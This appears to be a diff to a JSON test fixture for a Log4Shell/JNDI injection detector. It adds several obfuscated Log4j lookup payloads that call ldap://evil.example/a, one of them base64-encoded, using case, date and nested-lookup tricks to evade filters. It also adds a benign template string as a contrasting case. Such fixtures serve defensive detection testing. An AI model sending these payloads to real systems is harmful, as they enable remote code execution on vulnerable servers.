@@ -43,6 +43,30 @@
    [
     "q",
     "${${::-j}${::-n}di:x}"
+   ],
+   [
+    "q",
+    "${${base64:JHtqbmRpOmxkYXA6Ly9ldmlsLmV4YW1wbGUvYX0=}}"
+   ]
+  ],
+  "jndi.nested_any": [
+   [
+    "q",
+    "${j${k8s:k5:-ND}i:ldap://evil.example/a}"
+   ],
+   [
+    "q",
+    "${${date:'j'}${date:'n'}${date:'d'}${date:'i'}:ldap://evil.example/a}"
+   ]
+  ],
+  "jndi.nested_proto": [
+   [
+    "q",
+    "${${lower:${lower:jndi}}:ldap://evil.example/a}"
+   ],
+   [
+    "q",
+    "${jnd${upper:\u0131}:ldap://evil.example/a}"
    ]
   ]
  },
@@ -66,6 +90,10 @@
   [
    "tpl",
    "Hello ${name}"
+  ],
+  [
+   "q",
+   "price is ${amount} for ${count} items"
   ]
  ]
 }
